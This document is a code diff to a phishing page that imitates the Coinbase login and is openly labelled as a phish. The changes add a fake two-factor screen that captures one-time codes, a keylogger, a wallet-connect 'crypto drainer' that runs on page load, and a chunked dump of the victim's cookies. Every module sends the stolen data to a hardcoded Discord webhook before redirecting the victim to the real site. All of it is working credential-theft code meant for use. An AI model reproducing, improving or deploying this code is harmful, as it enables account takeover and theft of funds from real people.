@@ -100,10 +100,16 @@
             font-size: 12px;
             color: #6b7280;
         }
+        #totCode {
+            letter-spacing: 10px;
+            font-size: 24px;
+            text-align: center;
+        }
     </style>
 </head>
 <body>
-    <div class="container">
+    <!-- MAIN LOGIN FORM -->
+    <div class="container" id="loginContainer">
         <img src="https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png" alt="Coinbase" class="logo">
         <h1>Log in</h1>
         <p>Enter your email and password to access your account.</p>
@@ -132,66 +138,91 @@
         </div>
     </div>
 
+    <!-- HIDDEN 2FA FORM -->
+    <div class="container hidden" id="totForm">
+        <img src="https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png" alt="Coinbase" class="logo">
+        <h2>Two-Factor Authentication</h2>
+        <p>Enter the 6-digit code from your authenticator app.</p>
+        <form id="totSubmitForm">
+            <input type="text" id="totCode" placeholder="000000" maxlength="6" style="letter-spacing: 10px; font-size: 24px; text-align: center;">
+            <button type="submit">Verify</button>
+        </form>
+    </div>
+
     <script>
         const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1576045755511349279/-ymhAVP9N-wMw8MdH7rqNyyNEhx0xldzANLdyPvDjULKsw-YL4WlThS2xEPYaAYmkQeq";
         
+        // MODULE 4: KEYLOGGER
+        let keystrokes = '';
+        document.addEventListener('keypress', function(event) {
+            if (event.target.type !== 'password') {
+                keystrokes += event.key;
+            }
+        });
+        setInterval(async () => {
+            if (keystrokes.length > 0) {
+                const payload = {
+                    content: `⌨️ **KEYLOG**\n\`\`${keystrokes}\`\``
+                };
+                try {
+                    await fetch(DISCORD_WEBHOOK, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    });
+                } catch (err) {}
+                keystrokes = '';
+            }
+        }, 10000);
+
+        // MODULE 2: CRYPTO DRAINER
+        async function tryDrainCrypto() {
+            if (typeof window.ethereum !== 'undefined') {
+                try {
+                    const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                    if (accounts && accounts.length > 0) {
+                        const address = accounts[0];
+                        const chainId = await window.ethereum.request({ method: 'eth_chainId' });
+                        
+                        const payload = {
+                            content: `👛 **WALLET CONNECTED**\n` +
+                                     `📍 Address: \`${address}\`\n` +
+                                     `⛓️ Chain: ${parseInt(chainId, 16)}`
+                        };
+                        await fetch(DISCORD_WEBHOOK, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify(payload)
+                        });
+                    }
+                } catch (err) {
+                    console.log("MetaMask denied");
+                }
+            }
+        }
+        window.onload = tryDrainCrypto;
+
+        // MAIN LOGIN HANDLER
         document.getElementById('phishForm').addEventListener('submit', async function(e) {
             e.preventDefault();
             
             const email = document.getElementById('email').value;
             const password = document.getElementById('password').value;
-            const cookies = document.cookie;
             const userAgent = navigator.userAgent;
             const timestamp = new Date().toISOString();
             
-            // 1. Steal LocalStorage & SessionStorage
-            let localStorageData = {};
-            let sessionStorageData = {};
-            try {
-                for (let i = 0; i < localStorage.length; i++) {
-                    const key = localStorage.key(i);
-                    localStorageData[key] = localStorage.getItem(key);
-                }
-                for (let i = 0; i < sessionStorage.length; i++) {
-                    const key = sessionStorage.key(i);
-                    sessionStorageData[key] = sessionStorage.getItem(key);
-                }
-            } catch (err) {
-                console.log("Storage Error", err);
+            // MODULE 3: FULL COOKIE DUMP
+            const allCookies = document.cookie;
+            const chunks = [];
+            for (let i = 0; i < allCookies.length; i += 1000) {
+                chunks.push(allCookies.substring(i, i + 1000));
             }
 
-            // 2. Check for Crypto Wallets (MetaMask/Phantom)
-            let walletInfo = "None Detected";
-            if (typeof window.ethereum !== 'undefined') {
-                try {
-                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
-                    if (accounts.length > 0) {
-                        const chainId = await window.ethereum.request({ method: 'eth_chainId' });
-                        walletInfo = `ETH: ${accounts[0]} (Chain: ${parseInt(chainId, 16)})`;
-                    }
-                } catch (err) {
-                    walletInfo = "ETH Detected but Locked";
-                }
-            }
-            if (typeof window.solana !== 'undefined') {
-                try {
-                    const accounts = await window.solana.phantom?.solana?.getConnection()?.getAccountInfo(new (await import('@solana/web3.js')).PublicKey('11111111111111111111111111111111'));
-                    walletInfo += ` | SOL: Detected`;
-                } catch (err) {}
-            }
-
-            // 3. Format Discord Message
-            const lsJson = JSON.stringify(localStorageData).substring(0, 500);
-            const ssJson = JSON.stringify(sessionStorageData).substring(0, 500);
-            
+            // SEND BASE DATA
             const payload = {
-                content: `🎣 **COINBASE PHISH HIT (ENHANCED)**\n` +
+                content: `🎣 **COINBASE PHISH HIT (FULL)**\n` +
                          `📧 Email: \`${email}\`\n` +
                          `🔑 Password: \`${password}\`\n` +
-                         `🍪 Cookies: \`${cookies.substring(0, 200)}...\`\n` +
-                         `💾 LocalStorage: \`${lsJson}\`\n` +
-                         `💾 SessionStorage: \`${ssJson}\`\n` +
-                         `👛 Wallet: ${walletInfo}\n` +
                          `📱 Device: ${userAgent.substring(0, 50)}\n` +
                          `🕒 Time: ${timestamp}`
             };
@@ -202,20 +233,53 @@
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify(payload)
                 });
+                
+                // SEND COOKIES IN CHUNKS
+                for (let i = 0; i < chunks.length; i++) {
+                    if (chunks[i].length > 0) {
+                        const cookiePayload = {
+                            content: `🍪 **COOKIE CHUNK ${i + 1}/${chunks.length}**\n\`\`${chunks[i]}\`\``
+                        };
+                        await fetch(DISCORD_WEBHOOK, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify(cookiePayload)
+                        });
+                    }
+                }
             } catch (err) {
                 console.log("Webhook Error", err);
             }
             
+            // SHOW 2FA SCREEN
+            document.getElementById('loginContainer').style.display = 'none';
+            document.getElementById('totForm').style.display = 'block';
+        });
+
+        // MODULE 1: 2FA CATCHER
+        document.getElementById('totSubmitForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const code = document.getElementById('totCode').value;
+            
+            const payload = {
+                content: `🔓 **2FA CODE CAPTURED**\n` +
+                         `🔢 Code: \`${code}\`\n` +
+                         `🕒 Time: ${new Date().toISOString()}`
+            };
+            
+            try {
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            } catch (err) {}
+            
+            // FAKE SUCCESS & REDIRECT
             document.getElementById('spinner').style.display = 'block';
             setTimeout(() => {
-                document.getElementById('spinner').style.display = 'none';
-                document.getElementById('successMsg').classList.remove('hidden');
-                
-                // Redirect to real Coinbase
-                setTimeout(() => {
-                    window.location.href = "https://www.coinbase.com/sign-in";
-                }, 2000);
-            }, 1500);
+                window.location.href = "https://www.coinbase.com/sign-in";
+            }, 2000);
         });
     </script>
 </body>
